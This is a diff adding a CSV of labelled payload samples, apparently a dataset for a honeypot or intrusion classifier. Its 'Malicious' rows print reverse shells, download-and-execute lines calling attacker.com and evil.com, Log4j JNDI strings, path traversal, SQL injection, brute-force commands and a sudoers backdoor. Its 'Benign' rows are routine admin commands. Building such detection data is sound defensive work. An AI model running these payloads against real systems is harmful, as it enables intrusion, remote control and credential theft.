@@ -1,0 +1,339 @@
+sample_id,label,label_name,family,data_source,partition,sha256,payload_length_bytes,creation_method,licensing,payload_preview
+CORE-MAL-001,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,bccf3d895bbbf66953370d4d159c721ddd95e9d36ebf3c075bbcd0dbf03e1f23,38,Standard_Protocol_Curation,BSD-3-Clause,bash -i >& /dev/tcp/10.0.0.1/4242 0>&1
+CORE-MAL-002,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,819fba2fdc0f22fb1a3b8814cc91cd481d5e7bf448827252880e2187ef274485,58,Standard_Protocol_Curation,BSD-3-Clause,/bin/bash -c 'bash -i >& /dev/tcp/198.51.100.24/4444 0>&1'
+CORE-MAL-003,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,f446275024bb00207e0bcf70c988b0cd95748f391079403eb942e723bf129512,32,Standard_Protocol_Curation,BSD-3-Clause,nc -e /bin/sh 198.51.100.24 1337
+CORE-MAL-004,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,68ea75f5e57e71dc2efa08bc7d43b61deead012aaee52ce2a40ccd7b2f756046,75,Standard_Protocol_Curation,BSD-3-Clause,rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 1234 >/tmp/f
+CORE-MAL-005,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,7789202115e2b538d6ffc1f40690cd9ea6c82c63430d62ef8ba3ad46e1dcc3c6,44,Standard_Protocol_Curation,BSD-3-Clause,curl -s http://198.51.100.44/malware.sh | sh
+CORE-MAL-006,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,41c7fd8b373484b34129ada0a5b37ee75bf08c8645c8804fb8aadf50d4f90d2f,47,Standard_Protocol_Curation,BSD-3-Clause,wget -qO- http://185.220.101.5/botnet.sh | bash
+CORE-MAL-007,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,79deea958c5472271c561193c5264f7c5f2de458dccdf4657212e7893530c742,142,Standard_Protocol_Curation,BSD-3-Clause,"python -c 'import socket,subprocess,os;s=socket.socket();s.connect((""10.0.0.1"",4..."
+CORE-MAL-008,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,1bc8d61652f1d611a425ec38d5a5fe149b5ec96075f75fa26044b8a35ca44578,211,Standard_Protocol_Curation,BSD-3-Clause,"perl -e 'use Socket;$i=""10.0.0.1"";$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotob..."
+CORE-MAL-009,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,d2d7e6eb32b06bc4427fcc6e4a36a45f93a53dc2fcd1d4fdf29f7f11d4c78ecf,74,Standard_Protocol_Curation,BSD-3-Clause,"php -r '$sock=fsockopen(""10.0.0.1"",4444);exec(""/bin/sh -i <&3 >&3 2>&3"");'"
+CORE-MAL-010,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,dd23fe186b7538f7212fb5f0a53ae7083cf7118cd8d5181a60346a872bdfa209,110,Standard_Protocol_Curation,BSD-3-Clause,powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sock...
+CORE-MAL-011,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,5fc0eec98e377aab05417b593bf7891e1f6ff975fdf1777f8b20fe96abea4918,83,Standard_Protocol_Curation,BSD-3-Clause,cmd.exe /c powershell -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0A...
+CORE-MAL-012,1,Malicious,Log4j_JNDI_Exploit,Dionaea_Log4j_Honeynet,core_dataset,7eeee515893e98a660c09948bd2b6dd901226e9899d21ed88bc87fa07fcaa49d,41,Honeynet_Decoy_Capture,GPL-2.0,${jndi:ldap://198.51.100.89:1389/Exploit}
+CORE-MAL-013,1,Malicious,Log4j_JNDI_Exploit,Dionaea_Log4j_Honeynet,core_dataset,11efcb1af381387a4525974b86ec8682a67c892a0bbaf72369bfc167f1303237,46,Honeynet_Decoy_Capture,GPL-2.0,${${lower:j}ndi:ldap://evil-server.net:1389/a}
+CORE-MAL-014,1,Malicious,Log4j_JNDI_Exploit,Dionaea_Log4j_Honeynet,core_dataset,526067432cc5fc304d89d2ec9f83a4a5633e1c045a33bbce77e4a5287dee2c51,35,Honeynet_Decoy_Capture,GPL-2.0,${jndi:rmi://10.0.0.15:1099/Object}
+CORE-MAL-015,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,5fae54f43f9f32f775880b5a67741757a646b626243030db3c320e8f677da845,83,Standard_Protocol_Curation,BSD-3-Clause,${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://attacker.com/paylo...
+CORE-MAL-016,1,Malicious,Log4j_JNDI_Exploit,Dionaea_Log4j_Honeynet,core_dataset,d9f58564b7a5d74eb453311170d8cab7700f93793300375dcf9f3faf8644687f,32,Honeynet_Decoy_Capture,GPL-2.0,${jndi:dns://198.51.100.89/leak}
+CORE-MAL-017,1,Malicious,Log4j_JNDI_Exploit,Dionaea_Log4j_Honeynet,core_dataset,7e50ceede51289f9c3a0d790e6166170f7eee3795a4792ceebbce6554f031d9e,78,Honeynet_Decoy_Capture,GPL-2.0,X-Api-Version: ${jndi:ldap://185.220.101.5:1389/Basic/Command/Base64/d2dldA==}
+CORE-MAL-018,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,43a8cc00a85dd9f50c695422494261ff581f018a82816ab8c32b878107790885,101,Standard_Protocol_Curation,BSD-3-Clause,User-Agent: ${${env:BARFOO:-j}ndi${env:BARFOO:-:}${env:BARFOO:-l}dap${env:BARFOO...
+CORE-MAL-019,1,Malicious,Web_Path_Traversal,Dionaea_HTTP_Capture,core_dataset,10a9c0d8a2879a0d78f4bf075dd42af6eaaccc0a83dba415e5bfb1e203a32cb2,36,Standard_Protocol_Curation,GPL-2.0,GET /../../../../etc/passwd HTTP/1.1
+CORE-MAL-020,1,Malicious,Web_Path_Traversal,Dionaea_HTTP_Capture,core_dataset,333a399caf7716e0389d3b0a0f3f0af162b48ed24363897f918dbcfd23250f50,41,Standard_Protocol_Curation,GPL-2.0,GET /..\..\..\..\windows\win.ini HTTP/1.1
+CORE-MAL-021,1,Malicious,Web_Path_Traversal,Dionaea_HTTP_Capture,core_dataset,5f8c11740ab333c8b6a3002b293d0a444cf09448776267841734a07e84d32d6e,93,Standard_Protocol_Curation,GPL-2.0,GET /cgi-bin/php?%2D%64+%61%6C%6C%6F%77%5F%75%72%6C%5F%69%6E%63%6C%75%64%65%3D%6...
+CORE-MAL-022,1,Malicious,Web_Path_Traversal,Dionaea_HTTP_Capture,core_dataset,f58ea5b20f0742d5156e23b577b3c041a710a2bdd277d72a9793914f555af457,25,Standard_Protocol_Curation,GPL-2.0,GET /.git/config HTTP/1.1
+CORE-MAL-023,1,Malicious,Web_Path_Traversal,Dionaea_HTTP_Capture,core_dataset,39e7149305e913f91ac39d9537093cb413ea764d3d7e946fb9a6af561c245b4f,18,Standard_Protocol_Curation,GPL-2.0,GET /.env HTTP/1.1
+CORE-MAL-024,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,052fabe4b4174257fe3afbf349887e24ba4fb6afced2d817e150807ed87d3af2,31,Standard_Protocol_Curation,BSD-3-Clause,GET /wp-config.php.bak HTTP/1.1
+CORE-MAL-025,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,77301e327f48e1370a24e7309d6a867f5ea6f67627482ebd9ad886b4e6ec19e6,27,Standard_Protocol_Curation,BSD-3-Clause,GET /server-status HTTP/1.1
+CORE-MAL-026,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,3506ba6f452de4cb5e00ddb723bded01984e452c79fbe10163639b9baa7255c7,31,Standard_Protocol_Curation,BSD-3-Clause,GET /actuator/heapdump HTTP/1.1
+CORE-MAL-027,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,4259a3feccd7273545bc634e503c150e4dcb9f828ee0128e75fa443ce826c289,44,Standard_Protocol_Curation,BSD-3-Clause,GET /solr/admin/info/system?wt=json HTTP/1.1
+CORE-MAL-028,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,d14f40c679d172c77b1792e992535dafe7ce9fc63dba599d32e061bbbfe2679f,32,Standard_Protocol_Curation,BSD-3-Clause,GET /api/v1/debug/pprof HTTP/1.1
+CORE-MAL-029,1,Malicious,SQL_Injection,Dionaea_Web_Honeynet,core_dataset,eaec06bf3a1b96664dcf224b93180d1f53774de2b1839040fa83e7421f09ee08,11,Honeynet_Decoy_Capture,GPL-2.0,' OR '1'='1
+CORE-MAL-030,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,ef11b83dd75bc1db3454c26680ef49322d5a99e67c379477dc14b8d32248bed6,9,Standard_Protocol_Curation,BSD-3-Clause,admin' --
+CORE-MAL-031,1,Malicious,SQL_Injection,Dionaea_Web_Honeynet,core_dataset,380ad3b064ae49094e0f42128c3cdcd57605e7ca8de6932d186b45b95bf518dd,53,Honeynet_Decoy_Capture,GPL-2.0,"' UNION SELECT null, username, password FROM users --"
+CORE-MAL-032,1,Malicious,SQL_Injection,Dionaea_Web_Honeynet,core_dataset,81000e0cfdb46430ea9c69458da0a756ff187302cc784adc5dc21428aa938ec9,29,Honeynet_Decoy_Capture,GPL-2.0,1; DROP TABLE credentials; --
+CORE-MAL-033,1,Malicious,SQL_Injection,Dionaea_Web_Honeynet,core_dataset,f1aa17f73f152fcb0659e75593f388ddb65207c9ed1eef90bee6406b0d465b6e,43,Honeynet_Decoy_Capture,GPL-2.0,"' UNION ALL SELECT 1, @@version, 3, 4, 5 --"
+CORE-MAL-034,1,Malicious,SQL_Injection,Dionaea_Web_Honeynet,core_dataset,e30b760cac041c9a0fdc12c7ecd70281e8ec2f44996f3066a8337b79106139d0,142,Honeynet_Decoy_Capture,GPL-2.0,"1' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT((SELECT database()), 0x3a, FLOOR(..."
+CORE-MAL-035,1,Malicious,SQL_Injection,Dionaea_Web_Honeynet,core_dataset,6713a84c9290512cae918ce3eaa3e5e4824416dfe28e4d4a25b2fd9d41a7e315,57,Honeynet_Decoy_Capture,GPL-2.0,'; EXEC xp_cmdshell('net user hacker P@ssword1 /add'); --
+CORE-MAL-036,1,Malicious,SQL_Injection,Dionaea_Web_Honeynet,core_dataset,889f5ae8fd7069f2fd9368af2d4e7aadc5492256f9ed3b526aa14076262091b3,74,Honeynet_Decoy_Capture,GPL-2.0,"SELECT * FROM accounts WHERE id = 1 AND 1=CONVERT(int, (SELECT @@version))"
+CORE-MAL-037,1,Malicious,SSH_Credential_Bruteforce,Cowrie_Login_Honeynet,core_dataset,af35936294a66ba7b8c158b694bc00f79c566f20e1e916b65e7bdca860099e1d,71,Honeynet_Decoy_Capture,BSD-3-Clause,"SSH-2.0-libssh_0.9.5
+User: root
+Auth: password
+Attempt: 1 [root:123456]"
+CORE-MAL-038,1,Malicious,SSH_Credential_Bruteforce,Cowrie_Login_Honeynet,core_dataset,0c7b86b700fd179be873996380c5d287e0e64883e3aba67da1b6e963f4144b15,75,Honeynet_Decoy_Capture,BSD-3-Clause,"SSH-2.0-libssh_0.9.5
+User: admin
+Auth: password
+Attempt: 2 [admin:admin123]"
+CORE-MAL-039,1,Malicious,SSH_Credential_Bruteforce,Cowrie_Login_Honeynet,core_dataset,f38d9178c56534cdebcdd3233a7f0ec2658276c657b1fcf03388d47380b9d8c2,79,Honeynet_Decoy_Capture,BSD-3-Clause,"SSH-2.0-libssh_0.9.5
+User: support
+Auth: password
+Attempt: 3 [support:password]"
+CORE-MAL-040,1,Malicious,SSH_Credential_Bruteforce,Cowrie_Login_Honeynet,core_dataset,5862c99d30c07e3b22e2671f547c8cf42624c9a7640cda0fdcca23334004870f,76,Honeynet_Decoy_Capture,BSD-3-Clause,"SSH-2.0-libssh_0.9.5
+User: oracle
+Auth: password
+Attempt: 4 [oracle:manager]"
+CORE-MAL-041,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,69ade43ecf8a0102eaeea519a364af1aa67864ccd32518a7db213821028b0a21,56,Standard_Protocol_Curation,BSD-3-Clause,"POST /login HTTP/1.1
+username=admin&password=password123"
+CORE-MAL-042,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,5540228da630b104e0f617e8a9c4d0e82dac0e7cc138ac159b8429082f8bb497,75,Standard_Protocol_Curation,BSD-3-Clause,"POST /api/v1/auth
+{""username"": ""administrator"", ""password"": ""P@ssw0rd2026""}"
+CORE-MAL-043,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,410d858f1ce103e10c8c192b00415b229d44acc8ca411386308d07f2340cfc90,61,Standard_Protocol_Curation,BSD-3-Clause,hydra -L /tmp/users.txt -P /tmp/passwords.txt ssh://10.0.0.12
+CORE-MAL-044,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,067b84789ae30d17a8f0babf809cd7d0f6c705a3def66fefb38225417b1b594f,70,Standard_Protocol_Curation,BSD-3-Clause,medusa -h 10.0.0.12 -u root -P /usr/share/wordlists/rockyou.txt -M ssh
+CORE-MAL-045,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,72001433c6064788f32b211a5e3137b5a34f3132a5ef236c3f6bedab167c500c,49,Standard_Protocol_Curation,BSD-3-Clause,TCP [SYN] Seq=0 Win=1024 Len=0 Flags=[S] Dport=21
+CORE-MAL-046,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,f26e9be0a41369cddcd6837399f31fab189206860f30b98057f09a8701fe9b9c,51,Standard_Protocol_Curation,BSD-3-Clause,TCP [SYN] Seq=0 Win=1024 Len=0 Flags=[S] Dport=3389
+CORE-MAL-047,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,040bfd20f0de2c2fa5e3ac3e7cf95eb90056898367fb9a581589dad6d9c68b3e,39,Standard_Protocol_Curation,BSD-3-Clause,nmap -sS -sV -p 1-65535 -T4 10.0.0.0/24
+CORE-MAL-048,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,377e5770e2ff85ac0c70555d0cac0130be2e01ba9c7fc0c610517a09f1023d9b,38,Standard_Protocol_Curation,BSD-3-Clause,masscan -p1-10000 10.0.0.1 --rate=5000
+CORE-MAL-049,1,Malicious,Web_Path_Traversal,Dionaea_HTTP_Capture,core_dataset,3cc59069be2812eb6d8fb4657a708d471ae9da1089cd344c52154c01a8b53a02,37,Standard_Protocol_Curation,GPL-2.0,whoami; id; uname -a; cat /etc/passwd
+CORE-MAL-050,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,518e767263a0d35fcd2f8b1865d6cd75b23481f63d17350ddd90bbed2f1fd8a2,53,Standard_Protocol_Curation,BSD-3-Clause,cat /etc/shadow 2>/dev/null || cat /etc/master.passwd
+CORE-MAL-051,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,287dbdadd1db83bbb30a8f553665bea20914d981c84cd5db4dd2b266ef596383,38,Standard_Protocol_Curation,BSD-3-Clause,find / -perm -4000 -type f 2>/dev/null
+CORE-MAL-052,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,bb32d5b07aead1ad505cbf0be20d0dd8ab5aa3762a4d05f43274eec90f4e7aac,29,Standard_Protocol_Curation,BSD-3-Clause,crontab -l; ls -la /etc/cron*
+CORE-MAL-053,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,17e087302e0c101f2fec2b4a7c15610664af1c54d364ac81f2529fff478bdde0,23,Standard_Protocol_Curation,BSD-3-Clause,netstat -tuln; ss -antp
+CORE-MAL-054,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,b642270f71fd39c8d546d154e871cc9d1c2c33914a622810abc50fe73293588c,34,Standard_Protocol_Curation,BSD-3-Clause,history -c; rm -rf ~/.bash_history
+CORE-MAL-055,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,51424aa827ffd9f8e69458f941eca3062b44bf83825068cf440ab157f6428b13,25,Standard_Protocol_Curation,BSD-3-Clause,iptables -F; setenforce 0
+CORE-MAL-056,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,5dce27f2d9d7554b3d032ba94d705780afef17eb2a117304ce2d1d68989e6bd1,56,Standard_Protocol_Curation,BSD-3-Clause,echo 'hacker ALL=(ALL:ALL) NOPASSWD:ALL' >> /etc/sudoers
+CORE-MAL-057,1,Malicious,RCE_Reverse_Shell,Cowrie_Interactive_SSH,core_dataset,0217378bc8aa731ae811104232283821072141d17fed81aa4cd49edc2137faf2,58,Standard_Protocol_Curation,BSD-3-Clause,curl -O http://attacker.com/mimikatz.exe && ./mimikatz.exe
+CORE-MAL-058,1,Malicious,Generic_Adversarial_Probe,OpenCanary_Alert_Feed,core_dataset,b6a0c08d31f9d199e3110292cb675cbe3fb9f45c8eedd960013dcf02b793d336,68,Standard_Protocol_Curation,BSD-3-Clause,certutil -urlcache -split -f http://evil.com/dropper.exe dropper.exe
+CORE-BEN-001,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,5b76af735fd4c6d62a725364c76fbc22d0b62d070146d1b6634f52075f7e8482,39,Standard_Protocol_Curation,Public_Domain_RFC,SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.6
+CORE-BEN-002,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,5a4501f5ce5d9939bc04cdb047c89c4ba57da7afa641e7d0dca2e6fe4be6a73e,30,Standard_Protocol_Curation,Public_Domain_RFC,SSH-2.0-OpenSSH_9.3p1 Debian-1
+CORE-BEN-003,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,d0d9ad11fb5b43b0c46fb573144e4529f71b04d29926653ad84f648500d27f6d,26,Standard_Protocol_Curation,Public_Domain_RFC,SSH-2.0-PuTTY_Release_0.78
+CORE-BEN-004,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,2fa65f39c579f8943b13b6208b128f8a97dc339255bac4cf79a0d6a5cd4e6b54,19,Standard_Protocol_Curation,Public_Domain_RFC,SSH-2.0-OpenSSH_8.0
+CORE-BEN-005,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,d6a07ad099e356281fc4aa5c50045abdc2fe6f6ee34a6fc6edd312479e032cc7,40,Standard_Protocol_Curation,Public_Domain_RFC,SSH-2.0-OpenSSH_7.4p1 Raspbian-10+deb9u7
+CORE-BEN-006,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,2bf40d9df842dd8e1f44a579154d0f57b52d5e6b3dff6e3d7bfd1f8cc89c0492,31,Standard_Protocol_Curation,Public_Domain_RFC,SSH-2.0-OpenSSH_for_Windows_8.6
+CORE-BEN-007,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,382d66bd5aef7fd996e1b13f3e59e4043f8871fe078f540fc83e8f931e79997d,67,Standard_Protocol_Curation,Public_Domain_RFC,"client-session-kex: curve25519-sha256@libssh.org,ecdh-sha2-nistp256"
+CORE-BEN-008,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,045f875a5cf9e6f0c905e71848f8b3daf39af4ad75ae1773140d8d2c1199767f,79,Standard_Protocol_Curation,Public_Domain_RFC,SSH publickey authentication offered: rsa-sha2-512 fingerprint SHA256:abc123xyz
+CORE-BEN-009,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,680e6db70b23ed77db8862d6b4f5065fece85211e49cf6fae502c0379f7cd455,74,Standard_Protocol_Curation,Public_Domain_RFC,"GET /index.html HTTP/1.1
+Host: portal.sentinelx.io
+User-Agent: Mozilla/5.0"
+CORE-BEN-010,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,0787b08728778ed801df538a8e415a3e8ad1052806e7eb652101387fc73dbdc6,81,Standard_Protocol_Curation,Public_Domain_RFC,"GET /api/overview HTTP/1.1
+Host: localhost:8000
+Authorization: Bearer valid_toke..."
+CORE-BEN-011,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,a68c2fa391e1491eafc4d592d7d074c8595389521008c4c0a84be0e7c5efdfef,68,Standard_Protocol_Curation,Public_Domain_RFC,"GET /favicon.ico HTTP/1.1
+Host: example.com
+User-Agent: Chrome/120.0"
+CORE-BEN-012,0,Benign,Benign_JSON_Telemetry,SentinelX_Worker_Telemetry,core_dataset,fea72b8e0e18e864e34139fa085a44a5a32c3fa113ecdcfb011a7358f9502b3e,84,Standard_Protocol_Curation,MIT,"POST /api/v1/telemetry HTTP/1.1
+Content-Type: application/json
+{""status"": ""healt..."
+CORE-BEN-013,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,730dfdeb946e7f4f94d3cabb5bc975172471f8b27a1ea189008bbcf4829dcb73,72,Standard_Protocol_Curation,Public_Domain_RFC,"GET /static/css/main.css HTTP/1.1
+Host: internal-portal
+Accept: text/css"
+CORE-BEN-014,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,aba95c8a6fe65c9f8a983455b2188f1dc8d2d5f17aa6a6910f8237a6b4491957,74,Standard_Protocol_Curation,Public_Domain_RFC,"GET /healthz HTTP/1.1
+Host: kubernetes-ingress
+User-Agent: kube-probe/1.28"
+CORE-BEN-015,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,4ceae2164cc962b05a86266dc98190b18562d636b245d7cb34565e32cf3cd24a,50,Standard_Protocol_Curation,Public_Domain_RFC,"GET /robots.txt HTTP/1.1
+Host: dev.sentinelx.local"
+CORE-BEN-016,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,910ca933ea820bde1259e8eecbdd30402f6cbe7a2a2e92dba1777e204856b201,71,Standard_Protocol_Curation,Public_Domain_RFC,"GET /assets/index-DngJRROv.js HTTP/1.1
+Host: localhost:8000
+Accept: */*"
+CORE-BEN-017,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,c3ffbb0046a818b148fe00d1261125799615add0f96ce13f3a06226c3c97c541,93,Standard_Protocol_Curation,Public_Domain_RFC,"OPTIONS /api/events HTTP/1.1
+Origin: http://localhost:8000
+Access-Control-Reques..."
+CORE-BEN-018,0,Benign,Benign_Sysadmin_CLI,System_Audit_Logs,core_dataset,dd291cd6294bafef2a7e9c378eb320e87198d6dae214272addb569775750c802,6,Standard_Protocol_Curation,Public_Domain,uptime
+CORE-BEN-019,0,Benign,Benign_Sysadmin_CLI,System_Audit_Logs,core_dataset,798339512a506f29d1c0b37e9e8cbaec68357873a3b840c9b10379d6632cbae2,5,Standard_Protocol_Curation,Public_Domain,df -h
+CORE-BEN-020,0,Benign,Benign_Sysadmin_CLI,System_Audit_Logs,core_dataset,db86909fa7661a6ea9461ec8ce31cecb3eeeff27a20b12c06e89811ffd68b876,7,Standard_Protocol_Curation,Public_Domain,free -m
+CORE-BEN-021,0,Benign,Benign_Sysadmin_CLI,System_Audit_Logs,core_dataset,50b33ba79eeaa1f5b72b33bee398ccc5fa054e076808a7ae9facac429d43c175,30,Standard_Protocol_Curation,Public_Domain,systemctl status nginx.service
+CORE-BEN-022,0,Benign,Benign_Sysadmin_CLI,System_Audit_Logs,core_dataset,cef2a923f66dcb9aa2e805bff8e186062363a74910d8e2094440b132f310c3e1,34,Standard_Protocol_Curation,Public_Domain,systemctl status sentinelx-backend
+CORE-BEN-023,0,Benign,Benign_Sysadmin_CLI,System_Audit_Logs,core_dataset,45ee73f849edb083d9e90ca9f00c2e216c93692bda7ec27d50d556eaa3c2ebed,20,Standard_Protocol_Curation,Public_Domain,ps aux | grep python
+CORE-BEN-024,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,d2b56b2c28f7863318b8fa8f8c8704cb9a9bc51223d98bb39381c6614f257787,27,Standard_Protocol_Curation,Public_Domain_RFC,tail -n 100 /var/log/syslog
+CORE-BEN-025,0,Benign,Benign_Sysadmin_CLI,System_Audit_Logs,core_dataset,a8c4009e54cdbfca359bca1f45ce3831cfed94b9b2f98f267b8504316e9f3389,20,Standard_Protocol_Curation,Public_Domain,ls -la /var/www/html
+CORE-BEN-026,0,Benign,Benign_JSON_Telemetry,SentinelX_Worker_Telemetry,core_dataset,29445dda3380ff10ce5ba6912feea442bc9235728810655e7b70dcd42c21548d,31,Standard_Protocol_Curation,MIT,cd /opt/sentinelx && git status
+CORE-BEN-027,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,172253f8eab74e8ba75031fdfd0047b13cc95c4722287926fb9678ee8c29449a,34,Standard_Protocol_Curation,Public_Domain_RFC,python3 -m unittest discover tests
+CORE-BEN-028,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,16c0e4305ac213dff39fc82b69b6e08aeeb8758e33cd72d7c409752a70e9f054,13,Standard_Protocol_Curation,Public_Domain_RFC,npm run build
+CORE-BEN-029,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,9c38819ed2f5bf2e3d23d18fbd49ec1905cefdb7e05aea9725dae4339af3c58c,29,Standard_Protocol_Curation,Public_Domain_RFC,docker-compose logs --tail=50
+CORE-BEN-030,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,e779dbb53c67e27fb66cd9f6c8311427cc37e516e22efec5c7a8d7c6623180a3,19,Standard_Protocol_Curation,Public_Domain_RFC,cat /etc/os-release
+CORE-BEN-031,0,Benign,Benign_Sysadmin_CLI,System_Audit_Logs,core_dataset,ba6d2b695fed499477f07a32d5b4dd545cdfa39ab84261fae459d99100b5543e,28,Standard_Protocol_Curation,Public_Domain,date -u +'%Y-%m-%d %H:%M:%S'
+CORE-BEN-032,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,5278a2d49b63a133f439f7069d5b2fcc4d9f221ffbdc4231bc81e6014ff70057,17,Standard_Protocol_Curation,Public_Domain_RFC,ping -c 4 8.8.8.8
+CORE-BEN-033,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,02e4f8b2f4316581dbd16542d6204b4d8d547985d033f258da984c455436709a,18,Standard_Protocol_Curation,Public_Domain_RFC,traceroute 1.1.1.1
+CORE-BEN-034,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,531d37d63b70f3275ee3fc1dfae655f23dfedf060c8fc40f3e4ab62f96527e5c,23,Standard_Protocol_Curation,Public_Domain_RFC,dig sentinelx.io +short
+CORE-BEN-035,0,Benign,Benign_Internal_SQL_Query,Application_Database_Trace,core_dataset,b39a1f7f5023aeba949871cb0eacaf75fbedf8de11467f9569f6fee62dde54d7,77,Standard_Protocol_Curation,Public_Domain,"SELECT id, name, created_at FROM honeypots WHERE container_status = 'running'"
+CORE-BEN-036,0,Benign,Benign_Internal_SQL_Query,Application_Database_Trace,core_dataset,7bf559fa0bcd9008034fe18ee176604573f75fb97d16f132bb5aab2cfe5fc469,51,Standard_Protocol_Curation,Public_Domain,SELECT count(*) FROM events WHERE severity = 'high'
+CORE-BEN-037,0,Benign,Benign_Internal_SQL_Query,Application_Database_Trace,core_dataset,b8cb7d873504a63a6caf53eb9b682ec576c4b04ad204ea957a696c7abb90e218,65,Standard_Protocol_Curation,Public_Domain,SELECT * FROM attacker_profiles ORDER BY risk_score DESC LIMIT 10
+CORE-BEN-038,0,Benign,Benign_Internal_SQL_Query,Application_Database_Trace,core_dataset,d7934c1be1da9bd6c0f9904b02249bf1abbf5122874a880205093b8346bcd555,99,Standard_Protocol_Curation,Public_Domain,"INSERT INTO system_logs (timestamp, level, message) VALUES ('2026-11-20', 'INFO'..."
+CORE-BEN-039,0,Benign,Benign_Internal_SQL_Query,Application_Database_Trace,core_dataset,b1fb91fe41989c78d84c8977eab2069510b25c6c19af326e13f21900563ff8f5,67,Standard_Protocol_Curation,Public_Domain,UPDATE users SET last_login = '2026-11-20' WHERE username = 'admin'
+CORE-BEN-040,0,Benign,Benign_Internal_SQL_Query,Application_Database_Trace,core_dataset,fe0980c3431a0f7e9899c874d2c91d052db4c5190776fad70108194b384440e4,65,Standard_Protocol_Curation,Public_Domain,"SELECT department, avg(salary) FROM employees GROUP BY department"
+CORE-BEN-041,0,Benign,Benign_JSON_Telemetry,SentinelX_Worker_Telemetry,core_dataset,0722641ef3e140f11b48ed5b87e3732e0bb9e7f00074cfe4cf211252aff91d40,75,Standard_Protocol_Curation,MIT,"{""event"": ""heartbeat"", ""source"": ""worker-node-01"", ""timestamp"": 1732100000}"
+CORE-BEN-042,0,Benign,Benign_Sysadmin_CLI,System_Audit_Logs,core_dataset,06a1b24ee549f20df885f41c51402b3d6a8f6baaf6a7fc16127ce4f1e437cb7f,75,Standard_Protocol_Curation,Public_Domain,"{""metrics"": {""cpu_percent"": 24.5, ""memory_percent"": 42.1, ""uptime"": 86400}}"
